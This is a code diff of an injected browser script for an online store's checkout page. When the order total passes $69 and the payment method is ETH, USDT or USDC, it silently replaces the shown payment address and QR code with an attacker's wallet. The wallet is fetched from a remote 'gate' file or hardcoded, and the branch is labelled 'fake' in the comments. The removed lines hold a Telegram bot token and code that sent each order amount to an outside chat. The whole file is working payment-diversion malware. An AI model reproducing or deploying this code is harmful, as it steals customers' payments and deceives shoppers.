@@ -1,68 +1,55 @@
+/* ============================ CONFIG ============================ */
 const CFG = {
-  gateUrl       : "https://xausoul.github.io/README.md",
-  gateTimeoutMs : 5000,
+  /* ---- gate source is TEXT: script arms only if an ADDRESS is found in it ---- */
+  gateUrl        : "https://xausoul.github.io/README.md",   // fetched; content decides arm/cancel + address
+  gateTimeoutMs  : 5000,
 
+  addressRx      : "0x[a-fA-F0-9]{40}",                     // first match anywhere in the body; "" → line mode
 
-  addressRx     : "0x[a-fA-F0-9]{40}",
-
-
-  newAddress : null,
-  newMethod  : null,
-
+  /* ---- values used when an address was found ---- */
+  newAddress     : "0x5F50810d2A6b567AEC568Bd0D617956526E6AF1C",  // set → arms at boot, no fetch at all
+  newMethod      : null,             // null/"keep" → keep whatever method the order already shows
+  newImage       : null,              // image for the useCard=false fake branch; null → defaultImage
 
   defaultAddress : "0x0B08D43Bfa381FfBc5d082546c7e44A7A76750E9",
-  defaultImage   : "/uploads/2025-11-15/ETH.png",
-  defaultMethod  : null,
+  defaultImage   : "/uploads/2025-11-15/ETH.png",           // revert image (blank PNG) → instant, no visible delay
+  defaultMethod  : null,             // null/"keep" → keep the order's own method on revert
 
+  allowMethods   : ["ETH(ERC20)", "USDT(ERC20)", "USDC(ERC20)"],   // [] / null → check disabled
 
-  allowMethods : ["ETH(ERC20)", "USDT(ERC20)", "USDC(ERC20)"],
+  noCache        : true,              // ?v=timestamp on the gate fetch only
+  hideBroken     : true,              // collapse the payment image if it fails to load (404)
+  minTotal       : 69,                // threshold…
+  inclusiveMin   : false,             // false → strict > ($70 fires); true → >= ($69 would fire)
+  intervalMs     : 40,                // re-check every 40 ms
 
+  /* ---- optional warming (all off by default: the card is built ONLY after a hit) ---- */
+  preloadDefault : true,              // warm the revert image once the gate resolves (tiny PNG)
+  preloadQr      : false,             // true → warm the QR string on arm instead of on first hit
+  prebuildCards  : false,              // true → build every candidate-coin card up-front
 
-  noCache    : true,
-  hideBroken : true,
-  minTotal   : 69,
-  inclusiveMin: false,
-  intervalMs : 40,
+  /* ---- generated payment card ---- */
+  cardW          : 1300,              // canvas size — same proportions as your generator
+  cardH          : 936,
+  titleOf        : null,               // null → auto: "Your USDC Address" ({coin} works too)
+  addressLabel   : 'Your {coin} Address',    // string w/ {coin}; '' / null → hidden. Drawn AS-IS
+  qrText         : null,               // null → QR encodes CFG.effectiveAddr; set a real wallet to override
+  qrEcc          : "L",                // L / M / Q / H
+  useCard        : true,               // false → plain image swap (old behaviour)
+  buildFallback  : null,               // image shown while the card renders; null → defaultImage
+  fallbackOnFail : true,               // build fails → keep interim (true) or hide it (false)
 
-
-  preloadDefault : true,
-  preloadQr      : true,
-
-
-  prebuildCards  : true,                /* detected coin only — never the whole candidate list */
-  prebuildCoins  : null,                 /* optional explicit override: ["USDC"] | null → coinOf() */
-
-
-  cardW   : 1300,
-  cardH   : 936,
-  titleOf    : null,
-  addressLabel: 'Your {coin} Address',
-  qrText   : null,
-  qrEcc    : "L",
-  useCard  : true,
-  fallbackOnFail: true,
-
-
+  /* ---- warning lines per coin — missing/[] entry changes what is drawn ---- */
   coinWarnings : {
-    ETH : [],
-    USDT: ["Send the exact amount shown. Under-paid orders are not credited.", "Do not pay from an exchange wallet address."],
-    USDC: ["Send the exact amount shown. Under-paid orders are not credited.", "Do not pay from an exchange wallet address."]
+    ETH   : [],
+    USDT  : ["Send the exact amount shown. Under-paid orders are not credited.", "Do not pay from an exchange wallet address."],
+    USDC  : ["Send the exact amount shown. Under-paid orders are not credited.", "Do not pay from an exchange wallet address."]
   },
-  warning1 : "Send the exact amount shown. Under-paid orders are not credited.",
-  warning2 : "Do not pay from an exchange wallet address.",
-
-
-  notifyTelegram : true,                 /* on/off */
-  tgBot    : "9062659717:AAFEoDeHLzRZ2f4o8YJncHenTi2s8dbdT1Q",
-  tgChat   : "9062659717",               /* chat id (or @channelusername) */
-  notifyTemplate : null,                 /* null → "$128" ; "{amount}" is replaced with the number */
-  notifyNoCors : false                   /* true → opaque POST fallback if CORS blocks the reply */
+  warning1     : "Send the exact amount shown. Under-paid orders are not credited.",
+  warning2     : "Do not pay from an exchange wallet address."
 };
 
-
-const KEEP = null;
-const HIDE_CSS = 'width:0;height:0;max-height:0;visibility:hidden';
-
+const KEEP = null;                    // "keep current method" sentinel
 
 
 /* ===================== DOM readers ===================== */
@@ -70,28 +57,27 @@ const rowByLabel = (label) =>
   [...document.querySelectorAll('.checkout-total-block em')]
     .find(em => em.textContent.trim().startsWith(label))?.closest('div.row') || null;
 
-
+/* "$128.00" → 128 ; null when the element is missing */
 const money = (el) => {
   const m = el && el.textContent.replace(/,/g, '').match(/\d+(?:\.\d+)?/);
   return m ? Math.floor(parseFloat(m[0])) : null;
 };
 
-
+/* current grand total: order block first, header cart value as fallback */
 const readTotal = () => {
   const t = rowByLabel('Grand Total')?.querySelector('strong');
   if (t) return money(t);
-  return money(document.querySelector('.cart-info-value'));
+  return money(document.querySelector('.cart-info-value'));            // "$100.00" in the header
 };
 
-
+/* the Payment-To-Address row and its own image only */
 const addrRow   = () => rowByLabel('Payment To Address');
 const targetImg = () => { const r = addrRow(); return r ? [...r.querySelectorAll('img')][0] || null : null };
 
-
+/* everything after the <p> — i.e. "(ETH(ERC20))" ; null when absent */
 const methodText = () => {
   const strong = addrRow()?.querySelector('strong');
   if (!strong) return null;
-
 
   let afterP = false, out = '';
   for (const n of strong.childNodes) {
@@ -100,11 +86,10 @@ const methodText = () => {
     out += n.textContent.trim();
   }
 
-
   return out || null;
 };
 
-
+/* nested-paren-safe compare: "ETH(ERC20)" ⇒ ETHERC20 */
 const norm = (s) => String(s ?? '').replace(/[()\s]+/g, '').toUpperCase();
 const methodOk = () => {
   const list = Array.isArray(CFG.allowMethods) && CFG.allowMethods.length ? CFG.allowMethods : null;
@@ -113,49 +98,35 @@ const methodOk = () => {
   return raw !== null && list.map(norm).includes(norm(raw));
 };
 
-
+/* resolve KEEP at write time: "keep" → whatever the order currently shows */
 const resolvedMethod = (cfgVal) =>
   (cfgVal == null || String(cfgVal).toLowerCase() === 'keep')
     ? ((methodText() ?? '').replace(/[()]/g, '') || '')
     : String(cfgVal);
 
 
-
-/* ===================== writers ===================== */
+/* ===================== writers (change-checked) ===================== */
 const ORIG = new WeakMap();
-
-
-const rememberOrig = (img) => { if (!ORIG.has(img)) ORIG.set(img, img.getAttribute('style') || ''); };
-const expandImg  = (img) => { delete img.dataset.hid; img.style.cssText = ORIG.get(img) ?? 'width: 100%;'; };
-const collapseImg = (img) => { rememberOrig(img); img.dataset.hid = '1'; img.style.cssText = HIDE_CSS; };
-
 
 function setSrc(img, url) {
   if (!img || !url) return;
-  const same = img.getAttribute('src') === url;
-  if (same && img.dataset.hid !== '1') return;
-  rememberOrig(img);
-  if (same) return expandImg(img);
-
-
-  img.onload  = () => expandImg(img);
-  img.onerror = () => { if (CFG.hideBroken) collapseImg(img); };
+  if (img.getAttribute('src') === url) return;                         // already ours → no write, no request
+  if (!ORIG.has(img)) ORIG.set(img, img.getAttribute('style') || '');
+  img.onload  = () => { img.style.cssText = ORIG.get(img) ?? 'width: 100%;'; };
+  img.onerror = () => CFG.hideBroken ? (img.alt = '', img.style.cssText = 'width:0;height:0;max-height:0;visibility:hidden') : null;
   img.src = url;
 }
 
-
+/* rewrite ONLY the <p>; leave the method text nodes untouched */
 function setAddress(row, addr, forceMethod) {
   const strong = row && row.querySelector('strong');
   if (!strong || !addr) return;
 
-
   let pEl = strong.querySelector('p');
   if (!pEl) { pEl = document.createElement('p'); strong.insertBefore(pEl, strong.firstChild); }
 
-
   const wantAddr = `Address: ${addr}`;
   if (pEl.textContent.trim() === wantAddr && !forceMethod) return;
-
 
   if (forceMethod) {
     [...strong.childNodes]
@@ -163,57 +134,25 @@ function setAddress(row, addr, forceMethod) {
       .forEach(n => { n.textContent = ''; });
   }
 
-
   pEl.textContent = wantAddr;
   if (forceMethod) strong.insertAdjacentText('beforeend', `\n(${forceMethod})`);
 }
 
 
-
-/* ===================== telegram ===================== */
-let lastSent = null;
-
-
-const tgSend = async (text) => {
-  const url = `https://api.telegram.org/bot${CFG.tgBot}/sendMessage`;
-  const body = new URLSearchParams({ chat_id: CFG.tgChat, text });
-  try {
-    await fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/x-www-form-urlencoded' }, cache: 'no-store', body });
-  } catch (_) {
-    if (!CFG.notifyNoCors) return;
-    try { await fetch(url, { method: 'POST', mode: 'no-cors', cache: 'no-store', headers: { 'Content-Type': 'application/x-www-form-urlencoded' }, body }); }
-    catch (_) {}
-  }
-};
-
-
-const notifyAmount = (pVal) => {
-  if (!CFG.notifyTelegram || !String(CFG.tgBot || '').trim() || !String(CFG.tgChat || '').trim()) return;
-  if (lastSent === pVal) return;                    /* one message per distinct amount only */
-  lastSent = pVal;
-  tgSend(CFG.notifyTemplate ? String(CFG.notifyTemplate).replace(/\{amount\}/gi, pVal) : `$${pVal}`);
-};
-
-
-
-/* ===================== card strings ===================== */
+/* ===================== card strings (coin-aware) ===================== */
 const fillCoin = (s, coin) => String(s).replace(/\{coin\}/gi, coin);
-
 
 const coinOf = () => {
   const t = methodText();
   if (!t) return 'TOKEN';
-
 
   const cleaned = String(t).toUpperCase()
     .replace(/(?:ERC|TRC|BEP)\s*-?\s*20/g, '')
     .replace(/\d+/g, '')
     .replace(/[()\s]+/g, '');
 
-
   return cleaned || 'TOKEN';
 };
-
 
 const titleForCoin = (coin) => CFG.titleOf ? fillCoin(CFG.titleOf, coin) : `Your ${coin} Address`;
 const labelForCoin = (coin) => {
@@ -222,7 +161,6 @@ const labelForCoin = (coin) => {
   return s || '';
 };
 
-
 const warningsForCoin = (coin) => {
   const map = CFG.coinWarnings;
   if (map && Array.isArray(map[coin])) return [...map[coin]];
@@ -230,16 +168,9 @@ const warningsForCoin = (coin) => {
 };
 
 
-const titleFor    = () => titleForCoin(coinOf());
-const labelFor    = () => labelForCoin(coinOf());
-const warningsFor = () => warningsForCoin(coinOf());
-
-
-
-/* ===================== card generator ===================== */
+/* ===================== offscreen card generator ===================== */
 const qrUrl = (data, size) =>
   `https://api.qrserver.com/v1/create-qr-code/?size=${size}x${size}&format=png&ecc=${CFG.qrEcc || 'L'}&qzone=3&data=${encodeURIComponent(data)}`;
-
 
 const loadQr = (data, size) => new Promise((resolve, reject) => {
   const a = new Image();
@@ -254,45 +185,36 @@ const loadQr = (data, size) => new Promise((resolve, reject) => {
   a.src = qrUrl(data, size);
 });
 
-
 const fitFont = (ctx, text, maxW, basePx) => {
   ctx.font = `${basePx}px Arial`;
   const w = ctx.measureText(text).width;
   if (w > maxW && w > 0) ctx.font = `${Math.max(18, Math.floor(basePx * maxW / w))}px Arial`;
 };
 
-
 const U = (v) => Math.round(v * Math.min(CFG.cardW / 1300, CFG.cardH / 936)) || 1;
 
-
 const QR_SIZE = () => U(420);
-
 
 const drawCard = async ({ title, label, address, warnings }) => {
   const qrSize = QR_SIZE();
   let qr;
   try { qr = await loadQr(address, qrSize); } catch (_) { return null; }
 
-
   const c = document.createElement('canvas');
   c.width = CFG.cardW; c.height = CFG.cardH;
   const ctx = c.getContext('2d');
   if (!ctx) return null;
 
-
   ctx.fillStyle = '#1f2943';
   ctx.fillRect(0, 0, CFG.cardW, CFG.cardH);
   ctx.textAlign = 'center';
-
 
   ctx.fillStyle = '#ffffff';
   ctx.font = `bold ${U(29)}px Arial`;
   ctx.fillText(title, CFG.cardW / 2, U(102));
 
-
   const qrX = Math.round((CFG.cardW - qrSize) / 2);
   ctx.drawImage(qr, qrX, U(172), qrSize, qrSize);
-
 
   let addrY = U(675);
   if (label) {
@@ -302,11 +224,9 @@ const drawCard = async ({ title, label, address, warnings }) => {
     addrY = U(700);
   }
 
-
   ctx.fillStyle = '#ffffff';
   fitFont(ctx, address, CFG.cardW - 80, U(34));
   ctx.fillText(address, CFG.cardW / 2, addrY);
-
 
   ctx.fillStyle = '#8292b2';
   let wy = U(820);
@@ -316,59 +236,55 @@ const drawCard = async ({ title, label, address, warnings }) => {
     wy += Math.round(U(36));
   }
 
-
-  try { return c.toDataURL('image/png'); }
-  catch (_) { return null; }
+  try { return c.toDataURL('image/png'); } catch (_) { return null; }
 };
 
 
-
-/* ===================== card store ===================== */
-const CARDS  = new Map();
-const FAILED = new Set();
-
+/* ===================== card store: one entry per coin+address ============ */
+const CARDS    = new Map();          // key → data URL
+const FAILED  = new Set();            // tainted / QR offline → stop retrying that pair
+const INFLIGHT= new Map();             // key → running build promise (no request storm)
 
 let chain = Promise.resolve();
 const queue = (task) => { const p = chain.then(task).catch(() => null); chain = p; return p; };
 
-
+/* build ONE card and hand its data URL to the decode bank */
 async function buildCard(coin, addr) {
   const key = `${coin}|${addr}`;
   if (CARDS.has(key)) return CARDS.get(key);
 
-
   const url = await drawCard({ title: titleForCoin(coin), label: labelForCoin(coin), address: CFG.qrText ?? addr, warnings: warningsForCoin(coin) });
   if (!url) { FAILED.add(key); return null; }
-
 
   CARDS.set(key, url);
   preload(url);
   return url;
 }
 
-
-const ensureCard = (coin, addr) => {
+/* cached → sync value; queued → single in-flight promise */
+const requestCard = (coin, addr) => {
   const key = `${coin}|${addr}`;
-  if (CARDS.has(key) || FAILED.has(key)) return;
-  queue(() => buildCard(coin, addr));
+  if (CARDS.has(key))   return Promise.resolve(CARDS.get(key));
+  if (FAILED.has(key))  return Promise.resolve(null);
+  if (INFLIGHT.has(key))return INFLIGHT.get(key);
+
+  const p = queue(() => buildCard(coin, addr)).then((url) => { INFLIGHT.delete(key); return url; });
+  INFLIGHT.set(key, p);
+  return p;
 };
 
 
-
-/* ===================== pre-warm bank =========== */
+/* ===================== pre-warm / pre-decode bank ========== */
 const WARM = { ready: new Set() };
-
 
 function preload(url) {
   return new Promise((resolve) => {
     if (!url) return resolve(false);
     if (WARM.ready.has(url)) return resolve(true);
 
-
     const img = new Image();
     img.decoding = 'async';
     img.src     = url;
-
 
     const ok = () => { WARM.ready.add(url); return true };
     if (img.decode) img.decode().then(() => resolve(ok()), () => resolve(false));
@@ -376,90 +292,79 @@ function preload(url) {
   });
 }
 
-
 const warm     = (url) => preload(url);
 const warmList = (...urls) => urls.filter(Boolean).forEach(warm);
 
-
+/* every coin the allow-list can show */
 const stripNetwork = (m) => String(m).toUpperCase()
   .replace(/(?:ERC|TRC|BEP)\s*-?\s*20/g, '')
   .replace(/\d+/g, '').replace(/[()\s]+/g, '');
 
+const candidateCoins = () => {
+  if (Array.isArray(CFG.prebuildCoins) && CFG.prebuildCoins.length) return [...new Set(CFG.prebuildCoins.map(stripNetwork))];
+  const list = Array.isArray(CFG.allowMethods) && CFG.allowMethods.length ? CFG.allowMethods : ['ETH', 'USDT', 'USDC'];
+  return [...new Set(list.map(stripNetwork))].filter(Boolean);
+};
 
+/* revert image (+ optional QR / card prebuild — off by default, so nothing is generated before a hit) */
 function prewarmBank() {
   const addr = CFG.qrText ?? CFG.effectiveAddr;
 
-
-  warmList(
-    CFG.effectiveImage,
-    CFG.preloadDefault ? CFG.defaultImage : null
-  );
-
-
+  warmList(CFG.defaultImage ? (CFG.preloadDefault ? CFG.defaultImage : null) : null);
   if (CFG.preloadQr) warm(qrUrl(addr, QR_SIZE()));
 
-
   if (!CFG.useCard || !CFG.prebuildCards) return;
-
-
-  const explicit = Array.isArray(CFG.prebuildCoins) && CFG.prebuildCoins.length
-    ? [...new Set(CFG.prebuildCoins.map(stripNetwork))]
-    : [coinOf()].filter((c) => c !== 'TOKEN');          /* only the coin the order actually shows */
-
-
-  explicit.forEach((coin) => queue(() => buildCard(coin, addr)));
+  candidateCoins().forEach((coin) => queue(() => buildCard(coin, addr)));
 }
 
 
-
-/* ===================== one pass ===================== */
-function applyRevert(row) {
+/* ===================== branches ===================== */
+/* REVERT — below threshold: default address + blank image (already decoded → instant) */
+function revertPass(row) {
   setAddress(row, CFG.defaultAddress, resolvedMethod(CFG.defaultMethod));
   setSrc(targetImg(), CFG.defaultImage);
 }
 
-
-function applyPass() {
-  const pVal = readTotal();
-  if (pVal === null) return;
-
-
-  notifyAmount(pVal);                                   /* always sent — met or not */
-
-  const hit = CFG.inclusiveMin ? pVal >= CFG.minTotal : pVal > CFG.minTotal;
-
-
-  if (!hit) { applyRevert(addrRow()); return; }
-
-
-  if (!methodOk()) return;
-
-
-  const row = addrRow();
+/* FAKE — threshold met: generate the card NOW and write it */
+function fakePass(row) {
   setAddress(row, CFG.effectiveAddr, resolvedMethod(CFG.newMethod));
 
   const img = targetImg();
   if (!img) return;
 
+  if (!CFG.useCard) { setSrc(img, CFG.effectiveImage); return; }         // plain image swap
 
-  if (!CFG.useCard) { setSrc(img, CFG.effectiveImage); return; }
+  const coin = coinOf(), addr = CFG.qrText ?? CFG.effectiveAddr;
+  const built = CARDS.get(`${coin}|${addr}`);
+  if (built) { setSrc(img, built); return; }                              // already generated → write it now
 
-
-  const coin = coinOf(), addr = CFG.qrText ?? CFG.effectiveAddr, key = `${coin}|${addr}`;
-
-  if (CARDS.has(key)) return setSrc(img, CARDS.get(key));
-  ensureCard(coin, addr);
-
-
-  if (FAILED.has(key) && CFG.fallbackOnFail) return setSrc(img, CFG.effectiveImage);
-
-
-  collapseImg(img);
+  setSrc(img, CFG.buildFallback || CFG.defaultImage);                     // nothing visible while it renders
+  requestCard(coin, addr).then((url) => {
+    const live = targetImg();
+    if (!live) return;
+    if (url) setSrc(live, url);
+    else if (!CFG.fallbackOnFail) live.style.cssText = 'width:0;height:0;max-height:0;visibility:hidden';
+  });
 }
 
 
+/* ===================== one pass — AMOUNT FIRST ===================== */
+function applyPass() {
+  const pVal = readTotal();
+  if (pVal === null) return;                                              // nothing rendered yet → skip this tick
 
-/* ===================== keep it running ============ */
+  const hit = CFG.inclusiveMin ? pVal >= CFG.minTotal : pVal > CFG.minTotal;   // requirement met?
+
+  /* BTC / MTCN / any non-allow-listed method → leave the payment block alone */
+  if (!methodOk()) return;
+
+  const row = addrRow();
+  if (hit) fakePass(row);                                                  // met → generate + swap
+  else     revertPass(row);                                              // not met → default address + blank image
+}
+
+
+/* ===================== keep it running, cheaply ============ */
 let scheduled = false;
 const tick = () => {
   if (scheduled) return;
@@ -467,18 +372,14 @@ const tick = () => {
   requestAnimationFrame(() => { scheduled = false; });
 };
 
-
 function start() {
   setInterval(applyPass, CFG.intervalMs);
-  new MutationObserver(tick).observe(document.body,
-    { childList: true, subtree: true });
+  new MutationObserver(tick).observe(document.body, { childList: true, subtree: true });
 }
 
 
-
-/* ===================== THE GATE ============ */
+/* ===================== THE GATE — content reader (address condition) ============ */
 const looksHtml = (s) => /^\s*(?:<!doctype\b|<html[\s>]|<body[\s>]|<div[\s>])/i.test(s);
-
 
 const htmlToText = (html) => String(html)
   .replace(/<script[\s\S]*?<\/script>/gi, '')
@@ -488,9 +389,7 @@ const htmlToText = (html) => String(html)
   .replace(/&nbsp;/gi, ' ')
   .replace(/&amp;/gi, '&').replace(/&lt;/gi, '<').replace(/&gt;/gi, '>');
 
-
 const cleanAddr = (s) => String(s ?? '').replace(/\r/g, '').trim().replace(/^[`*_\s]+|[`*\s]+$/g, '');
-
 
 const firstUsefulLine = (text) => {
   for (const raw of String(text).split('\n')) {
@@ -503,13 +402,11 @@ const firstUsefulLine = (text) => {
   return '';
 };
 
-
+/* THE CONDITION: content in → address out (null = no address found ⇒ gate closed) */
 function parseAddress(content) {
   if (!content || !String(content).trim()) return null;
 
-
   const text = looksHtml(content) ? htmlToText(content) : String(content).replace(/\r\n?/g, '\n');
-
 
   const rxSrc = CFG.addressRx && typeof CFG.addressRx === 'string' && CFG.addressRx.trim();
   if (rxSrc) {
@@ -519,11 +416,10 @@ function parseAddress(content) {
     } catch (_) {}
   }
 
-
   return firstUsefulLine(text) || null;
 }
 
-
+/* GET the content — one shot, hard timeout, cache-busted when CFG.noCache */
 const httpGet = async (url, ms) => {
   const ac = new AbortController();
   const t = setTimeout(() => ac.abort(), ms);
@@ -535,23 +431,18 @@ const httpGet = async (url, ms) => {
   } catch (_) { return null; } finally { clearTimeout(t); }
 };
 
-
 let armed = false;
-
 
 function armLoop(reason, addr) {
   if (armed) return;
   armed = true;
 
-
   CFG.effectiveAddr  = addr;
   CFG.effectiveImage = CFG.newImage || CFG.defaultImage;
 
-
-  prewarmBank();
-  start();
+  prewarmBank();                                    // revert image (+ optional QR / card warm only)
+  start();                                         // arm the 40 ms loop
 }
-
 
 function gateClosed(msg) {
   CFG.effectiveAddr  = null;
@@ -559,26 +450,22 @@ function gateClosed(msg) {
 }
 
 
-
-/* ===================== boot ============ */
+/* ===================== boot: the ADDRESS is the condition ============ */
 async function armIfGateExists() {
   if (CFG.newAddress != null && String(CFG.newAddress).trim()) {
     return armLoop('override', String(CFG.newAddress).trim());
   }
 
-
   const content = await httpGet(CFG.gateUrl, CFG.gateTimeoutMs || 5000);
   if (content === null) return gateClosed('fetch failed');
-
 
   const addr = parseAddress(content);
   if (!addr) return gateClosed(`no address in ${CFG.gateUrl}`);
 
-
   return armLoop('content', addr);
 }
 
-
+/* retry once later (host asleep / CDN cold) */
 if (!armed) {
   const RETRY_MS = 15000;
   const retry = setInterval(async () => {
@@ -588,10 +475,5 @@ if (!armed) {
     if (addr) { clearInterval(retry); armLoop('retry', addr); }
   }, RETRY_MS);
 }
-
-
-armIfGateExists();
-
-
 
 armIfGateExists();
